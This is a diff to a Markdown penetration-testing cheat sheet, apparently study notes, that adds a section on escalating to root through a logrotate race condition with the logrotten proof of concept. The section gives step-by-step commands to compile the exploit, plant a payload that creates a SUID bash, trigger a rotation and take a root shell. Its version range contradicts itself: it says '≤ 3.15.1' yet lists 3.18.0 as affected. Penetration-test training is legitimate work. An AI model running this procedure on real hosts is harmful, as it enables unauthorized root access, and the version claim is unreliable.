@@ -8,7 +8,7 @@ category: Local root on Linux
 platforms: [linux]
 services: []
 ports: []
-tags: [privilege-escalation, enumeration, sudo, suid, cron, capabilities, kernel, ssh-keys, writable-files, path, gtfobins, wildcard, restricted-shell, rbash, credential-hunting, strace, lxd, docker, groups, ld-preload, kubernetes, kubelet, docker-socket, container-escape, logrotate]
+tags: [privilege-escalation, enumeration, sudo, suid, cron, capabilities, kernel, ssh-keys, writable-files, path, gtfobins, wildcard, restricted-shell, rbash, credential-hunting, strace, lxd, docker, groups, ld-preload, kubernetes, kubelet, docker-socket, container-escape, logrotate, race-condition, symlink]
 attack: [T1548.001, T1068, T1053.003, T1574.007, T1552.001, T1083, T1548.003, T1611, T1610, T1613]
 summary: The checks that turn a user shell into root: sudo rights, SUID binaries, cron jobs, capabilities, writable files and PATH. Run the enumeration, then exploit the one good finding.
 references:
@@ -283,9 +283,24 @@ screen -v; pkexec --version; sudo -V | head -1               # pin the exact ver
 searchsploit <service> <version>                             # find a matching public exploit
 ```
 
-`logrotate` is the same idea with a twist: if you can **write a log file** that a root-run `logrotate` rotates, and its version is vulnerable (3.8.6, 3.11.0, 3.15.0, 3.18.0), the [logrotten](https://github.com/whotwagner/logrotten) PoC wins a root shell on the next rotation — match the exploit mode to the `create`/`compress` option set in `/etc/logrotate.conf`.
+`logrotate` has its own twist on this — a root-level race condition exploited with logrotten; see **Logrotate race condition** below.
 
 Prefer a configuration win over a memory-corruption or kernel exploit, which can crash the host — see [searchsploit](/cpts/#tool-searchsploit) and [linux-exploit-suggester](/cpts/#tool-linux-exploit-suggester).
+
+## Logrotate race condition (logrotten)
+
+`logrotate` (≤ 3.15.1 — including 3.8.6, 3.11.0, 3.15.0 and 3.18.0) rotates logs as root, and there is a race between it **renaming the log's directory** and **creating the fresh log file**. Win that window by swapping the directory for a symlink, and logrotate writes the new, root-owned file wherever the symlink points — a write-what-where as root. The [logrotten](https://github.com/whotwagner/logrotten) PoC automates the race. You need: a log file (or its parent directory) you can write to, logrotate running as root, and a `create`/`compress`/`copy` directive in its config.
+
+```bash
+logrotate --version                     # <= 3.15.1 is vulnerable
+find /var/log /home -name '*.log' -writable 2>/dev/null   # a log you can write = a rotation you can race
+gcc logrotten.c -o logrotten            # build the PoC (fetch logrotten.c from the repo first)
+echo 'cp /bin/bash /tmp/bash; chmod +s /tmp/bash' > payloadfile   # payload: a SUID bash (or a reverse shell)
+./logrotten -p payloadfile /home/user/backups/access.log &        # arm the race (-c for a compressed log, -t DIR for a custom target)
+cp access.log.1 access.log              # trigger a rotation (or: echo x >> access.log / touch it / sudo logrotate -f)
+```
+
+By default logrotten lands the payload in `/etc/bash_completion.d/`, which root's shell sources on the next login — so wait for `Done!`, let a root session fire it, then `/tmp/bash -p` for a root shell. Tune `-s <secs>` (sleep before writing) and raise priority with `nice -n -20` if the race is tight; it is harder to win inside a container or on LVM, so retry.
 
 ## Escaping a restricted shell
 
